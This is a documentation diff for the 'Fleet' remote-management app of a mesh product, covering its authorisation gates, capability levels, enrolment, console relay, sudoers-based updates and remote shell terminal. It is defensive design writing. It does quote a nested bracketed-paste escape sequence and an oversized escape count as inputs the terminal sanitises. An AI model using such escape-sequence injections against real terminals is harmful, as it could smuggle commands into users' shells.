@@ -1,2081 +1,342 @@
-# Fleet — remote management and automated deployment
-
-A built-in app, served at `/fleet` in the console. Modules:
-[`fleet.py`](../../src/apps/fleet.py) (protocol + both roles),
-[`fleet_state.py`](../../src/apps/fleet_state.py) (the trust ledger),
-[`fleet_host.py`](../../src/apps/fleet_host.py) (machine facts + the update
-plan), [`fleet_ssh.py`](../../src/apps/fleet_ssh.py) (LAN scan + SSH),
-[`fleet_provision.py`](../../src/apps/fleet_provision.py) (bootstrap),
-[`fleet_outbox.py`](../../src/apps/fleet_outbox.py) (what is waiting to be sent
-to each peer), [`fleet_report.py`](../../src/apps/fleet_report.py) (what a
-managed node says, before it is kept), [`fleet_web.py`](../../src/apps/fleet_web.py) (the console bridge).
-
-> **Off by default.** It can open a shell: we do not enable it just because it
-> shipped. `--fleet` at launch, or the **Enable** button in the console's Apps
-> section. See [`Docs/AppStore/guide`](../AppStore/guide) for deployed apps, and
-> below for installing/uninstalling a **built-in** app.
-
-## The two roles
-
-Every node runs the same app and can play both roles:
-
-- **agent** — it obeys: answers status, runs its own package manager, opens a
-  shell, scans its LAN, provisions machines it can reach. Only for an operator
-  **it has enrolled**, and only for the **capabilities** that enrolment
-  granted;
-- **operator** — it drives: asks nodes to enrol it, keeps the list of those that
-  accepted, sends them commands.
-
-## Authorisation — three independent gates
-
-A command runs only if all three hold. They are independent on purpose: one
-giving way is not enough.
-
-1. **The mesh has authenticated the sender.** The DATA payload carries a
-   `src_id` proven by the E2E session (ML-DSA + certificate chain).
-2. **They are enrolled here, with this capability.** The ledger is local,
-   persistent, and grows only by an explicit local decision.
-3. **The command carries a fresh signature over its own bytes.** Every request
-   embeds an app-auth assertion (see [`Docs/AppAuth/guide`](../AppAuth/guide))
-   whose audience is **this** node, whose `purpose` names the capability, and
-   whose `ctx` is the hash of the request body. A command replayed, redirected
-   or altered does not verify.
-
-Gate 3 is defence in depth over gate 1, but it brings what gate 1 cannot: the
-proof is **portable**. "This node authorised exactly this command, at this
-instant" stays verifiable once the session is gone — which is what makes a
-remote-execution feature **auditable** and not merely functional.
-
-> **The accepted exception: the shell.** Signing every keystroke would cost one
-> post-quantum signature per character. **Opening** a shell is signed; the
-> keystrokes that follow are bound to the `sid` returned and travel over the
-> same end-to-end encrypted channel, from the same authenticated peer. The
-> signed act is "open a shell in my name", which is the act that matters. Input
-> naming a `sid` from **another** node is dropped.
-
-## Capabilities
-
-From the most harmless to total. One never implies another — except `full`,
-which is the one grant whose meaning *is* "every other one".
-
-| Capability | What it allows |
-|---|---|
-| `status` | reading uptime, load, memory, disks |
-| `logs` | reading that node's log, and following it live as it is recorded |
-| `links` | reading which nodes that one is connected to, and following it live — the mesh map's third layer |
-| `invite` | asking **that node** for an invitation to its network, good for one machine. It works only where that node may itself invite: its network's main machine, or one it named |
-| `update` | running the machine's package manager upgrade |
-| `scan` | scanning this machine's LAN for SSH hosts |
-| `provision` | installing NMesh on machines of that LAN |
-| `shell` | opening an interactive shell as the node's user — **and browsing, downloading and uploading its files**, which is the same authority through a different door |
-| `docker` | driving that machine's docker: containers, images, compose stacks, and the Portainer in front of them. **Equivalent to root** — the docker socket is |
-| `manage` | driving this node's **web console** remotely — **the target's console password is still required** |
-| `govern` | deciding what that node **trusts**: pinning signing keys, installing releases, minting invitations, pinning roots, granting apps their permissions, exposing the console. Needs `manage` to be of any use |
-| `passwordless` | opening this node's console **without** its password: the grant is the second key. Needs `manage` to be of any use |
-| `apps` | using this node's **apps** from a remote console: chat's page, and every operation an app declares — not only those it marked as travelling. Needs `manage` to be of any use |
-| `full` | **everything**: every capability above, every console operation answered as if the operator sat at this machine (those that never travel included), and the nodes this one manages, reached *through* it |
-
-### Three levels, and what each right really weighs
-
-A person asked to grant fourteen names cannot weigh them, so the console groups
-them (`fleet_state.LEVELS`, sent in the snapshot and in the `relation` answer as
-`levels`):
-
-| Level | Rights it ticks |
-|---|---|
-| **See** | `status`, `logs`, `links` |
-| **Maintain** | the same, and `invite`, `update`, `scan`, `manage` |
-| **Full control** | `full` |
-
-`shell`, `docker`, `provision` and `govern` are in neither of the first two: each
-leads to the whole machine or to what it trusts, so ticking one is giving full
-control under a smaller name. `passwordless` and `apps` weigh as Maintain, and no
-level ticks them: they are asked for by name. Each capability carries its own weight in one place
-(`fleet_state.CAP_LEVEL`, sent as `capabilities[].level`), and its description
-says so. The wire names are unchanged: a level is a way to show them, never a
-right a node checks.
-
-## Enrolment — the notification
-
-1. On the operator's PC: the **Nodes** section, the **Request access to a node**
-   button, paste the node id and tick the capabilities.
-2. On the target node: a **"Requests to manage this node"** strip appears at the
-   top of `/fleet`. Somebody has to answer.
-3. **Review & accept** opens the list of capabilities asked for. It can
-   **narrow**, never widen: approving cannot grant more than the request
-   displayed. A list with nothing in it, or with a name nobody knows, is
-   **refused** and the request keeps waiting: only the absence of a list
-   (`nmeshctl fleet approve <id>`) means "as asked". On the page the button waits
-   until something is ticked, and "Access granted" is said on the console's word,
-   never on having sent the request — a refusal stays in the dialog with its reason.
-4. On acceptance the operator receives a **signed grant** it keeps — proof that
-   this node really consented, verifiable months later.
-
-Nothing is granted before that human answer. A repeated request **refreshes**
-the entry instead of stacking up, and the queue is capped: a peer cannot drown
-the notification.
-
-**Nor can a crowd of them.** Node ids are free, so a full queue used to mean that
-nobody could ask any more. Places are now kept apart: a machine this console
-already deals with always gets one, and strangers have `MAX_STRANGERS` (16) among
-machines directly linked to us and as many among the others. In a full pool the
-oldest gives way once it has waited `PENDING_HOLD` (10 minutes) from the **first**
-time it asked — asking again does not renew it — and the newcomer is turned away
-until then. `turned_away` in the snapshot counts those. Which machines are
-directly linked is read from the node's links, and needs the app to hold that
-permission; without it, all strangers share one pool.
-
-**What we accept is what we asked for.** An approval can only be for a request of
-ours, and gives at most the rights we asked. A machine we installed can only
-claim the rights that installation granted, whatever its claim says.
-
-`Revoke` cuts the relationship both ways, tells the other end, and closes the
-shells opened by that peer.
-
-### Telling a machine that is switched off
-
-The end of a relation takes effect here at once. The other end may be off, and
-used never to learn of it: it went on listing a machine it had lost, or asking for
-a right nobody would grant. What we owe it is now written in the ledger
-(`fleet-notices`) and said again until it answers: after `NOTICE_FIRST` (20 s),
-then three times longer each time up to an hour, across restarts, for 30 days at
-most and `MAX_NOTICES` (256) at once. The snapshot lists them in `to_tell`.
-
-Nothing in the protocol acknowledges a revocation, so each one is followed by a
-status request that the revoked node must refuse: that refusal is the proof that
-it was heard, and older versions send it too. Making the relation again settles
-the notice, so an old goodbye never undoes a new agreement.
-
-Cancelling a request nobody has answered sends `ENROL_NARROW` with no rights and
-`withdraw`, which takes it out of the queue over there. An older version ignores
-that mark; if somebody approves the request later, the approval is refused and
-that node is told we gave up. Only an **end** is repeated: a narrower list sent to
-a machine that is off is not.
-
-## `manage` — driving another node's console
-
-The operator opens **their own** console, picks a node in a context selector,
-and the whole console starts talking about that node: overview, peers,
-transports, apps, configuration, trace, password. One interface, two machines.
-
-### Two keys, two people
-
-This is the property that makes it acceptable:
-
-| Key | Held by | What it opens |
-|---|---|---|
-| the `manage` grant | a human **on the target node** (they accept the request) | the channel |
-| the target's console password | the operator | the session |
-
-Neither on its own opens anything. A compromised operator holding the grant has
-nothing until they know the password; someone who knows the password has nothing
-until a node has granted them `manage`.
-
-The password is typed once, travels **only** inside the mesh's E2E session, and
-is neither stored nor logged. The token the remote console returns stays **in
-the local console's memory**, indexed by the local session that opened it: the
-browser never sees it, and signing out locally closes every remote session
-opened from there.
-
-### `govern` — operating a machine, and deciding what it trusts
-
-`manage` is a big grant and it has one shape: *drive that console*. Everything an
-operator does to a node they look after is inside it — its settings, its
-transports, its apps, its links, its trace, its password. What is **not** inside
-it is the handful of things that are not operation but judgement:
-
-| What `govern` covers | Why it is not `manage` |
-|---|---|
-| accepting and dropping **signing keys** | which keys this node accepts a program from |
-| **installing** a version, going back, `updates.mode` | what program this machine becomes, and whether a person is asked |
-| pinning the signer of an **app**, installing and watching it | whose apps it takes |
-| making an **invitation**; creating, naming, banning in its **network** (`invite.*`, `members.*` but reading) | who is let into its network — a credential, not a setting |
-| **roots**, revoking a membership, forgiving a node | whose word it takes, and what it holds against whom |
-| what an **app** may do there | a permission is given by whoever answers for the node |
-| the **settings** that decide any of it: automatic updates, the branch followed, where the console listens and whether over TLS | the same decisions, under a setting's name |
-
-Handing somebody the console so they can restart a service should not hand them
-the choice of what the machine is allowed to run next. So it is a second word,
-asked for and accepted like every other, revoked like every other, and useless
-on its own — `manage` is what carries the call.
-
-With it, **everything a node can do is reachable from a console anywhere**, the
-four-hundred-second operations included: those travel as *jobs* rather than as
-calls (`Docs/Architecture/control-plane.md`). Without it, a console reaches
-every read and every operational write, and none of the rows above.
-
-### `passwordless` — when nobody can type the second key
-
-There is one machine where that table breaks: **one you provisioned yourself**.
-It generated its console password on first start and printed it to a log on a
-box with no screen — nobody typed it, nobody knows it, and `manage` opens a
-channel whose second key does not exist. "How do I find out the password of a
-node I deployed?" has no good answer, so the answer is a right instead:
-
-| | `manage` alone | `manage` + `passwordless` |
-|---|---|---|
-| what opens the session | the target's console password | the grant itself |
-| who decides | a human on the target, then whoever knows the password | a human on the target, once |
-| how it is given | the enrolment a human accepts | the same — or the **pre-authorisation** on a machine being provisioned |
-
-It is a way past the *password*, never past authorisation. Everything else
-holds: the mesh session, the ledger entry with that exact capability, and a
-fresh signature over the request (`CONSOLE_SESSION`, purpose
-`fleet.passwordless`). `manage` is still required — a session that could only be
-spent elsewhere is a secret handed out for no reason — and the app checks both.
-
-The session is minted by the console itself, **in the process**, not over the
-loopback: what authorises it is the ledger, and a token asked for over HTTP
-would be a token anybody on that machine could ask for. What comes back is an
-ordinary console session: same sliding expiry, dropped by the same password
-change.
-
-**Taking the right back ends the sessions it opened.** Untick `passwordless` (or
-`manage`, or cut the operator off entirely) and every session minted for that
-node is revoked at once — like `shell`, a revocation that only stopped the
-*next* one would have revoked nothing. At most `MAX_GRANT_SESSIONS` (4) are held
-per operator; a fifth pushes the oldest out and ends it.
-
-In the console, a node that granted it appears in the context selector with no
-"password needed" mark, and switching to it asks for nothing. Once in, the
-ordinary **Settings → Console password** page is right there: set a password you know,
-and take the right back if you would rather have the two keys again.
-
-### `apps` and `full` — the apps, and then everything
-
-`manage` drives the console and stops at the apps, on purpose: somebody else's
-conversations were never part of managing their machine. **`apps`** is the
-grant that says they are. With it, an operator driving this node from their own
-console sees *its* chat — conversations, contacts, pictures — and reaches every
-operation any app on it declares, the ones the app kept at home included. The
-app's own `remote` mark still decides for a console holding only `manage`.
-
-**`full`** is everything, said once: every other capability (checked as such
-wherever a grant is checked — `FleetState.allows` and `may_use` read it through
-`effective_caps`), and a console that answers as it would to somebody at the
-machine. Two things change beyond the sum of the others:
-
-- the operations that never travel (`apps.token`, `web.request`) do;
-- **this node becomes a jump host.** Its fleet page travels, so the operator
-  approves *its* requests and drives the nodes *it* manages, with the rights it
-  holds there; and a call can be addressed one node further on — `X-NMesh-Then`
-  at the operator's console, the `node` field in the relayed document, the
-  console's own `X-NMesh-Node` written on this side — so a console reaches a
-  node it has no grant on, through one that has. That is the whole reason it is
-  a grant of its own: it is the one that makes a right on this machine a right
-  on others.
-
-Both are read from **this node's** ledger at the door, like `govern`, and
-written as headers beside the replay marker (`APPS_HEADER`, `FULL_HEADER`); a
-call that names a further node without `full` is refused, never obeyed and
-never quietly run here. The ledger keeps what a human ticked: holding `full`
-shows as `full`, and narrowing to less is unticking it. What a page is handed
-about a managed node carries both: `caps`, the ticked list it shows and edits,
-and `allows`, that list with `full` expanded — the one a page asks before
-offering an action (the fleet snapshot's `managed` rows and `fleet.relation`).
-
-### The relay reinvents nothing
-
-The target node does not answer by itself: it **replays the call against its own
-console**, over HTTP on loopback, exactly as a browser on that machine would
-(`src/apps/fleet_console.py`). So the session check, the body caps, **the
-login's slowing of guesses**, every route and every refusal are the ones
-already written and already tested. The app is a pipe, not an authority. The
-console's self-signed certificate is **pinned** by fingerprint: a process
-squatting the port cannot answer in its place.
-
-### What the relay carries, and what decides
-
-Most of what an operator does now travels as a **control frame** to one route,
-`POST /api/control`: one request naming an operation, one answer
-([`../Architecture/control-plane.md`](../Architecture/control-plane.md)). What
-that frame may ask for is decided by the far node's own declaration —
-`remote=True`, one operation at a time — so the permission is a list that node
-keeps about **itself** rather than a rule about the shape of a URL. An operation
-that does not say so is refused there, with a code the page can act on, and
-nothing new becomes reachable by being added.
-
-The apps are on the same channel, with the same rule: an operator managing this
-node reaches an app operation only if the app declared that one as reachable
-from a distance (`remote=True`) — or holds `apps`, which reaches them all. Chat
-declares none, and fleet declares only `relation` — a read of this node's
-ledger. That closed a gap the denylist could not: `/api/chat/*` was refused,
-but the *app call* route was not, so chat's declared operations were reachable
-through it.
-
-Beside it, the routes that have not moved onto the plane yet are still relayed
-by path, and each family opens with a grant of its own
-(`console_path_refusal`):
-
-| Family | Opens with | Why not with less |
-|---|---|---|
-| `/api/chat/*` | `apps` | somebody else's conversations are no part of managing their machine, unless they said so |
-| `/api/fleet/*` | `full` | a managed node is not a **bounce** unless it said so: this is a grant propagating to every node *that one* manages |
-| `/api/remote/*` | `full` | the relay driving the relay — the operator reaching on through this node |
-| anything that is not `/api/` | never | the page is already served locally; there is nothing to fetch over there |
-
-Methods: `GET` and `POST` only.
-
-Two operations on the plane are **local only**, and the reason is a ceiling
-rather than a secret: dialling every address of a node (`node.retry`, up to a
-minute) and asking the directory for a name (`pseudo.lookup`, a Kademlia round)
-both take longer than the 25 s a relayed call has. They used to be relayed and
-would simply run out somewhere in the middle. The plane refuses at *declaration*
-anything that claims to be reachable remotely and does not fit
-(`REMOTE_BUDGET`), so this cannot be got wrong by adding an operation.
-
-### Bounds
-
-| Bound | Value | Reason |
-|---|---|---|
-| a relayed request's body | 24 KiB (one frame) | beyond that, a clear message: do it from the node itself |
-| a reassembled response | 512 KiB | on both sides; beyond that, an explicit error, **never** a truncated response |
-| splitting a response | 32 KiB per frame | a busy node's snapshot does not fit in one frame |
-| concurrent hosted calls | 8 per peer | a peer cannot open an unbounded number of local sockets |
-| the duration of a call | 25 s | a stuck call must not hold a mesh handler |
-| remote sessions | 8 per local session, 1 h of inactivity | bounded memory, automatic forgetting |
-
-### In the interface
-
-The selector appears only if the fleet app is running **and** at least one node
-has granted `manage`. Once connected, a **warning strip** and the rail's mark
-change colour: "which machine am I on" must never be a guess when every
-destructive button on the page points elsewhere.
-
-## Changing the rights of an existing relationship
-
-Rights are not frozen at enrolment. Two moves, **deliberately asymmetric**:
-handing a right back concerns only whoever holds it, granting one commits the
-machine that bears it.
-
-### Three levels, and the list behind them
-
-A grant is a list of capabilities: that is what travels and what is stored. The
-page shows a **level**, three lists with a name, and keeps the capabilities
-behind **Customise**. The words, the grouping and the picker are written once
-(`nodeview.py`, `rightsPicker`), for this page and for a machine's own sheet.
-
-The lists and what each right weighs are the console's (`levels` and
-`capabilities[].level`, above), and the same ones written in the page for an older
-node that sends neither. A level only ticks boxes; the boxes are the answer. A
-grant that is none of the three reads "Customised", never the nearest level, and a
-level needing a capability that is not on offer (an approval can only narrow)
-cannot be chosen. `full`, and `shell`, `docker`, `provision` or `govern` in any list, show
-in red as full control, because that is what each of them gives.
-
-A machine's card says both directions on two lines, each with its own **Change**:
-**What you can do there** (`caps`, granted by that machine) and **What it can do
-here** (granted here).
-
-### The "Who can act on this machine" view
-
-The **Who can act on this machine** section on `/fleet`: the list of nodes that can
-act on this machine, each with its level. **Change what it can do** opens the
-choice in a sheet of its own, since the cards are redrawn whenever something
-moves; **Apply** applies it immediately — additions included. That is legitimate and
-it is the only place a right is added: the person ticking is on the machine that
-carries the consequence, and already holds the authority the right delegates.
-Unticking everything ends that node's rights **here**, and only those: what this
-node holds over there is a separate grant, and stays. The page does not offer it:
-the button waits, and **Cut off** — which asks first, and ends both — is the way
-to end the relationship.
-
-The operator is told by an `ENROL_GRANT` restating the grant, so that their own
-list stops showing buttons that would now be refused — and starts showing one
-that would not. That grant is accepted on their side only for the entry of the
-node that signed it. When the last right goes, an `ENROL_REVOKE` says so — which
-every version reads as *both* directions — unless the two nodes manage each
-other: then the grant is restated **empty** (`caps: []`), which ends that half
-alone. A node of 0.4.123 or earlier ignores an empty grant, so its list goes on
-showing rights this one refuses; it loses nothing it should keep.
-
-### Asking for one more right (**What you can do there → Change**, operator side)
-
-Ticking a capability you do not have sends an `ENROL_REQUEST` carrying **the
-complete set** you want. On the target side that is exactly the enrolment
-notification: parked for a human, never auto-accepted, and the approval can only
-**narrow** what was asked. The strip shows "More rights requested" along with
-what the requester already holds, so the delta is readable.
-
-There is **no path** that widens a grant without a human on the target machine.
-That is the property that prevents escalation: otherwise the weakest capability
-would be enough to reach the others.
-
-### Handing a right back (`ENROL_NARROW`, 0x06)
-
-Unticking a capability you hold removes it **at once**, asking nobody's
-permission: nobody needs to approve you holding *less*. The effect is local
-first (a node that never hears us still leaves us with less), then announced by
-a signed `ENROL_NARROW`.
-
-On the target side, this frame is the only one accepted with no human, and it is
-because it is **intersected** with what the sender already holds: at worst, a
-forged or replayed frame removes rights from its own sender. Handing back the
-last right is an `ENROL_NARROW` with an empty list: it ends that half, and
-whatever the other node may do *here* is left alone. The page asks first, naming
-the machine; rights ticked in the same go are then sent as a first request
-(`enrol`), since there is nothing left to add them to.
-
-**A right that goes takes what it opened with it**, whichever way it goes — a
-revocation from either side, a right handed back, a narrower list applied here,
-or an approval that left it out: shells and half-finished uploads with `shell`,
-sessions with `manage` or `passwordless`, a log follow with `logs`, a link follow
-with `links`. Otherwise revoking would only stop the *next* one. The two follows
-also read the ledger again for every push, and anything that waited on the node
-(a log read, a shell starting) reads it again after the wait.
-
-An unknown capability name is **not** read as "no rights": the request is
-refused. Otherwise a typo would become a cut-off.
-
-## `invite`: a right of its own, on purpose
-
-*"Let me add somebody to your mesh"* and *"let me drive your console"* are not
-the same ask, and having to grant the second to obtain the first is the
-over-grant this ledger is here to prevent. So the two are independent, and
-`manage` does **not** imply `invite`.
-
-Making one from that node's own console is on the other side of the same line: it is
-`invite.create`, which `govern` covers — so driving a node's console does not get you
-there either, and neither of the two grants is a way round the other. `invite` remains
-the narrow one, and the one to give when *an invitation from that node* is all somebody
-needs.
-
-The node asked checks the right, makes the invitation as it would for itself
-([`../Architecture/network.md`](../Architecture/network.md#inviting)), and can take the
-right back at any moment. It must be one that may invite in its network; an ordinary
-member answers that it may not. The operator is no part of the membership that results.
-
-`INVITE_REQUEST` carries `{form, seconds}`; `INVITE_ISSUED` comes back with `{form,
-text, expires_at}`. The number of seconds is a request: 15 minutes unless said and at
-most an hour for a short code, an hour unless said and at most a day for a long
-invitation. Making one asks other nodes to check an address, so it runs **off the
-receive loop** and the operator waits up to 80 seconds. When it cannot be made, the
-reason comes back with a key the page has a sentence for (`why`).
-
-The text **is** the secret, so it is treated like one: it never enters the activity log
-(a bounded list that sits on a screen), the console holds it until the dialog that asked
-collects it, and the collection is a **read once** — a second poll gets nothing. What the
-log says is that an invitation was issued and how long it lasts.
-
-## `update` and `shell`: two routes to root, deliberately different
-
-There is **no** "root" capability. There are two capabilities whose security
-properties have nothing in common, and that is on purpose.
-
-### `update` — unattended, therefore narrow
-
-Updating needs root **with no human in front**. Giving the node's account a
-general sudo rule for it would mean any bug in the process is a root bug — the
-same bug that otherwise reaches an unprivileged account and stops there.
-
-The right granted is therefore **a script**, and the sudoers rule names only
-that path, with no arguments:
-
-```
-nmesh ALL=(root) NOPASSWD: /usr/local/lib/nmesh/nmesh-update
+# Fleet — look after other machines from one console
+
+Fleet lets one node (the **operator**) see, update and drive other nodes that
+agreed to it, and install NMesh on new machines over SSH. It is a built-in app,
+served at `/fleet` in the console. Every node runs the same app and can play both
+roles.
+
+> **It is off by default, because it can open a shell.** Turn it on with
+> `--fleet` at launch, `./install.sh --fleet`, or the **Enable** button on its
+> card in the console's **Apps** page. It has to run on both machines.
+
+This page is how to use it. How it works inside — messages, storage, limits, how
+a container is replaced — is in [`fleet-internals`](fleet-internals).
+
+## Read this before granting anything
+
+- **A command runs only if three independent checks pass**: the mesh proved who
+  is asking; that node was granted **that right** by a person on this machine;
+  and the request carries a fresh signature over its own content, made for this
+  machine.
+- **Terminal, Docker, Install on others and Trust are each full control under a
+  smaller name.** A terminal reaches everything the node's account does, its
+  identity key included; the Docker socket is root on that machine; the third
+  sends code to other machines; the fourth decides what programs the machine
+  accepts. The page shows them in red.
+- **Full control is a jump host.** Whoever holds it on a machine also acts on the
+  machines *that one* manages, with its rights there.
+- **Console without password** removes the second key: the grant alone opens the
+  console.
+- Nobody can widen their own rights. A right is added only by a person on the
+  machine that gives it; the one exception is a machine you install yourself,
+  which grants what you chose in the form.
+- Taking a right back also ends what it had opened: terminals, uploads, console
+  sessions, log and link follows.
+
+## The page
+
+The rail holds **Machines**, **Who can act on this machine**, **Install on a new
+machine** and, under **Tools**, **Docker**, **Terminal**, **Logs** and
+**Activity**. The bell lists the requests waiting for an answer and the
+operations running or finished; a click goes to the part concerned.
+
+## Managing a machine that already runs NMesh
+
+1. On your console: **Machines → Ask a machine for access**. Paste the machine's
+   id (40 characters, shown at the top right of its own Fleet page), give it a
+   label if you like, choose what you want to do there, **Send request**. The
+   card then says *Waiting for its answer*; **Cancel the request** takes it back.
+2. On that machine: **Who can act on this machine** shows "… asks to act on this
+   machine". **Review** opens the list of rights asked for. A person can untick
+   some, never add one, then **Grant access** — or **Deny**.
+3. Your console receives a signed grant, and the machine's card comes alive.
+
+Nothing is granted before that answer. **Check the id, not the name**: a node
+chooses its own name.
+
+The same from a terminal on the machine being asked:
+
+```bash
+nmeshctl fleet requests                       # who is asking
+nmeshctl fleet approve <id>                   # as asked
+nmeshctl fleet approve <id> --caps status,logs   # less than asked
+nmeshctl fleet deny <id>
 ```
 
-Two details do all the work:
+### Three levels of rights
 
-- the script lives under `/usr/local/lib`, **not in the installation prefix** —
-  that one belongs to the node's account, which could otherwise rewrite what it
-  is allowed to run as root;
-- it **refuses every argument** and runs a fixed sequence (the detected package
-  manager's plan): nothing the node sends influences it, not a package name, not
-  a flag, not a shell string.
-
-Granted by `./install.sh` (the default; `--allow-update` names it explicitly),
-removed by `./install.sh --no-allow-update` — which **also rewrites the systemd
-unit**, because a unit hardened
-with `NoNewPrivileges=yes` makes the kernel refuse `sudo` and renders the right
-unusable (see [`FAQ.md`](../../FAQ.md)). The node now detects that **before**
-running `sudo`: `can_update` is false and the refusal names the cause and the
-fix, instead of relaying a `sudo` message about a kernel flag. The sudoers file
-is **validated by `visudo` before being installed**: a file that does not parse
-can break `sudo` for the whole machine.
-
-**Homebrew** is the exception: it refuses to run as root, so it is run as the
-node's own account, with no `sudo` and no grant. A node that is itself root says
-so instead (`update_blocked`).
-
-Without that right, `update` falls back on `sudo -n <manager>` — which, on a
-cleanly installed node (a service account with no sudo rule), fails. The console
-therefore shows `update_granted`: "the right is there" or "we are counting on a
-passwordless sudo" are two different things.
-
-### `shell` — attended, so typing `sudo` is enough
-
-The remote shell runs on a pty of which it is the **controlling terminal**
-(`TIOCSCTTY` ioctl). Without that, the session has no terminal at all:
-`/dev/tty` does not open, `sudo` refuses to ask for a password ("a terminal is
-required") and job control is off. That used to be the case; it no longer is.
-
-The consequence: to become root in a fleet shell you type `sudo`, and **a human
-who knows the password types it**. There is no permanent credential-free root
-access, and nothing to grant in advance.
-
-In the browser, the panel is a real terminal: keystrokes go out **raw** (Ctrl-C,
-Tab, arrows, Ctrl-D), nothing is echoed locally, and an emulator written for the
-occasion interprets the escape sequences. That is what makes a password prompt
-correct: the remote pty turns echo off, and there is nothing on this side to
-display it — where a line-by-line text field would have shown it in the clear.
-
-The shell is started with **`TERM=xterm-256color`**, `COLORTERM=truecolor` and a
-UTF-8 locale, whatever the node process itself inherited. `TERM` names the
-terminal at the other end, and that is always the console's emulator: a node
-started from a Linux console used to pass on `TERM=linux`, every program then
-drew with that console's sequences, and `top` set its cursor shape with one the
-emulator mistook for a question — and answered, into `top`'s input, for as long
-as it ran.
-
-### The keyboard
-
-Text arrives the way it arrives in any editable field: the session keeps a
-transparent `textarea` on the cursor, and what is typed into it is read from its
-`input` event. Only what is not text — Enter, the arrows, a function key, a
-control chord — is read off the key itself. That is the one path every keyboard
-actually types through: **AltGr** (`|`, `~`, `#`, `{` on an AZERTY keyboard, which
-the panel used to drop), a **dead key**, an **input method** (whose candidate
-window opens on the cursor because the field is there), and a **phone's**
-keyboard, which names no key at all. On a Mac, Option types characters rather
-than acting as Meta. Modified keys carry their modifier (Ctrl-Left is
-`CSI 1;5 D`, which is how readline jumps a word).
-
-| Keys | What they do |
+| Level | What it gives |
 |---|---|
-| Ctrl-C | copies while something is selected, `^C` otherwise |
-| Ctrl-Shift-C | copies the selection |
-| Ctrl-V, Ctrl-Shift-V, Shift-Insert | paste — see below |
-| Shift-PageUp / PageDown, the wheel | scroll the scrollback |
-| double / triple click | select a word (a path, an address, an identifier) / a line |
-| Enter, after a session ended | opens a new one on the same machine |
+| **See** | State, Logs, Links |
+| **Maintain** | the same, and Invite, System update, Network search, Console |
+| **Full control** | everything, including the machines it manages |
 
-**What is pasted is text.** Every control character except tab and end of line is
-taken out (`pasteText`), escape and the 8-bit ones included: removing only the
-bracket marker was not enough, since a marker hidden inside another
-(`ESC[20` `ESC[201~` `1~`) leaves one behind. When the program asked for bracketed
-paste the text goes between the marks. When it did not, a text of several lines
-would run line by line, so it is shown and asked about first. A text dropped,
-or put in by a keyboard's clipboard strip, takes the same way, and so does the line field of
-the Fleet page.
+**Customise** shows the rights one by one; a list that is none of the three reads
+*Customised*. A level is only a way to tick boxes: what is sent, stored and
+checked is the list of rights.
 
-**What is sent is sent in order, and its answer is read.** One request at a time,
-each at most `SHELL_CHUNK` bytes, well under the size the far node drops without a
-word; a paste over `SHELL_PASTE_MAX` is refused and says to send a file. If a
-piece is refused, the rest is dropped, the reason is shown once, and the end mark
-is still owed, so the program does not stay inside a paste.
-
-**What a program prints cannot hold the page.** A count in an escape sequence is
-the program's (`CSI 999999999 b`); the work is bounded by the screen. Output is
-drawn in slices of a few milliseconds with the page let through in between, an
-unterminated string sequence is not read again from its start at each chunk, and a
-cell keeps at most `T_CELL_MAX` characters.
-
-### When the session ends, or the link does
-
-What the session is doing is said **over** the screen, never painted into it:
-"Opening…", "Connection lost, trying again…", "This session is over: 1", with
-**Open a new one** (or Enter) — the way a terminal window offers to
-reconnect rather than going dead. A page that opened a shell reads it by the
-**request's id** (`?rid=`), not by node: reading by node picked up whichever
-shell on that machine was newest, a forgotten one from another tab as readily
-as the one just asked for. And a refusal from the far node — no `shell` right,
-too many open — comes back at once with its reason (409, `failed: true`)
-instead of twenty empty reads and "That session is gone".
-
-Re-attaching to a shell this console already holds replays its recent output
-into a fresh screen (signing in again on `/term` does this too: it resumes the
-session of the page instead of building a second one over it) **without answering** the questions in it: they were asked
-of a terminal that is gone, and answering them again types the answers into
-whatever is running now.
-
-### A paste, and a program that does not read
-
-The pty is written without blocking, and what it cannot take yet waits
-(`SHELL_IN_MAX`, 512 KiB). It used to be written straight away: a paste past what
-the kernel holds lost its end, or stopped the whole node until the program read.
-On the operator's side a paste is cut into `SHELL_INPUT_MAX` frames sent in order,
-and one past `SHELL_PASTE_MAX` (256 KiB) is refused whole, in words, before a byte
-leaves — half a command is worse than none. If the queue over there does overflow,
-the terminal says how much was dropped. What is typed after a large paste,
-Ctrl-C included, waits behind it.
-
-### Last words, and a shell nobody is looking at
-
-- A shell that ends sends **everything it printed** before its close, then the
-  exit status the process really had, waiting `SHELL_LAST_WORDS` (30 s) for a slow
-  link. `echo bye; exit 3` used to show neither.
-- A console **attends** the shells its pages are reading: every 12 s it sends an
-  empty input, which an older node takes as nothing typed. A silent program that
-  somebody is watching therefore outlives `SHELL_IDLE_TIMEOUT`, and one that prints
-  for ever with nobody there no longer does: it ends after `SHELL_UNATTENDED` (4 h).
-- When all `MAX_SHELLS` are taken, the one left alone longest gives its place to
-  a new one, provided nobody has attended it for `SHELL_YIELD` (5 minutes).
-
-### The machine shown is the machine connected
-
-A picker beside a terminal is read as its title, so while a session is held the
-picker names **its** machine and a chip beside it says "Connected to …". Choosing
-another one is a question; a yes closes the shell first, a no leaves everything
-where it was. The same goes for **Open a terminal** on another machine's card,
-and for a machine that leaves the list while its shell is open: it stays named.
-A session that merely ended is forgotten when another machine is chosen, so
-Enter cannot reopen it under the wrong name.
-
-Under that, every session has a **turn** (`ShellSession.begin`). A read is held
-for as long as the shell is quiet, so the answer of the last session routinely
-arrives during the next one: an answer from another turn is dropped, keys typed
-but not yet sent are dropped, and a shell that finishes opening after it was
-given up is closed on its machine rather than left there.
-
-### What a full-screen program needs, and gets
-
-A log pane shows what a shell *printed*. A terminal shows what a program
-*drew*, and the two only coincide for programs that draw nothing. `btop`,
-`htop`, `vim` and `less` all do the same handful of things, and any one of them
-missing is a screen of garbage rather than a missing feature:
-
-| What the program does | What it needs from the terminal |
-|---|---|
-| takes the screen without eating the scrollback | the **alternate screen** (`?1049`), a grid of its own, given back untouched |
-| animates a list instead of repainting it | a **scroll region** (`DECSTBM`), and insert/delete of lines and characters inside it |
-| paints panels and gauges | **backgrounds**, from the eight colours through the 256-colour cube to 24-bit — and *erase* painting the current background, or every panel comes back the colour of the page |
-| lays its whole screen out once | the **size**, pushed to the pty, so the boxes are drawn to the width that exists |
-| responds to a click or a wheel | **mouse reporting** (`?1000`/`?1002`/`?1003`, SGR encoding), and only while it asked for it |
-| asks the terminal a question | an **answer** — a cursor-position report it never gets is a hang, not a missing feature. And *only* a question: `CSI ? … c` and the `>`/`=`/`<` families are other sequences that happen to share a final byte, and reading `CSI > 4;2 m` (vim negotiating its keyboard) as an attribute dimmed everything after it |
